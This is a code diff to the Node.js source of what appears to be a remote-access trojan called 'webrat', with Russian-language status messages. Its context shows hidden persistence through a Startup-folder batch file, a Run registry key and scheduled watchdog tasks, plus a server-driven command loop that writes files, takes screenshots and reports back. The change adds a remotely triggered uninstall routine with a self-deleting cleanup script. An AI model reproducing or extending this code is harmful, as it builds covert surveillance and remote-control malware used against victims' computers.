@@ -18,7 +18,7 @@ const CONN = __CONN__;
 const NEWCONN = __NEWCONN__;
 const SHOT = __SHOT__;
 const SYS = __SYS__;
-const COPY = __COPY__;
+const COPY = __COPYON__;
 const COPYDIR = '__COPYDIR__';
 const COPYNAME = '__COPYNAME__';
 const SCHTASK = __SCHTASK__;
@@ -164,6 +164,10 @@ function addTask(name, target, everyMinute) {
   } catch {}
 }
 
+function startupFile() {
+  return path.join(process.env.APPDATA || '', 'Microsoft', 'Windows', 'Start Menu', 'Programs', 'Startup', 'webrat.bat');
+}
+
 function install() {
   const target = targetPath();
   try {
@@ -176,8 +180,7 @@ function install() {
 
   if (STARTUP) {
     try {
-      const startup = path.join(process.env.APPDATA || '', 'Microsoft', 'Windows', 'Start Menu', 'Programs', 'Startup');
-      fs.writeFileSync(path.join(startup, 'webrat.bat'), `@echo off\r\nstart "" /min node "${target}"\r\n`);
+      fs.writeFileSync(startupFile(), `@echo off\r\nstart "" /min node "${target}"\r\n`);
     } catch {}
   }
   if (RUNKEY) {
@@ -195,6 +198,32 @@ function install() {
       addTask(WDNAME || 'webrat_wd', cmdFile, true);
     } catch {}
   }
+}
+
+function uninstall() {
+  try {
+    execSync('reg delete "HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run" /v webrat /f', { windowsHide: true, stdio: 'ignore' });
+  } catch {}
+  try { fs.unlinkSync(startupFile()); } catch {}
+  try { execSync(`schtasks /delete /tn "${TASKNAME || 'webrat'}" /f`, { windowsHide: true, stdio: 'ignore' }); } catch {}
+  try { execSync(`schtasks /delete /tn "${WDNAME || 'webrat_wd'}" /f`, { windowsHide: true, stdio: 'ignore' }); } catch {}
+
+  try {
+    const self = process.argv[1];
+    if (!self) return;
+    const dir = path.dirname(self);
+    const script = path.join(os.tmpdir(), `wr_un_${Date.now()}.cmd`);
+    fs.writeFileSync(script, [
+      '@echo off',
+      'timeout /t 2 /nobreak >nul',
+      `del /f /q "${self}" 2>nul`,
+      `del /f /q "${path.join(dir, 'wdt.cmd')}" 2>nul`,
+      `rd /q "${dir}" 2>nul`,
+      'del /f /q "%~f0" 2>nul'
+    ].join('\r\n'));
+    spawn('cmd', ['/c', script], { detached: true, stdio: 'ignore', windowsHide: true }).unref();
+    setTimeout(() => process.exit(0), 700);
+  } catch {}
 }
 
 // ---- webhook ----
@@ -384,6 +413,7 @@ async function main() {
           fs.writeFileSync(c.arg, buf);
           data = `записано ${buf.length} б`;
         } else if (c.type === 'shot') data = await shot();
+        else if (c.type === 'uninstall') { uninstall(); data = 'удалено'; }
         else data = 'неизвестная команда';
       } catch (e) { ok = false; data = String(e.message || e); }
       await post('/api/agent/result', { id: ID, cid: c.cid, ok, data });
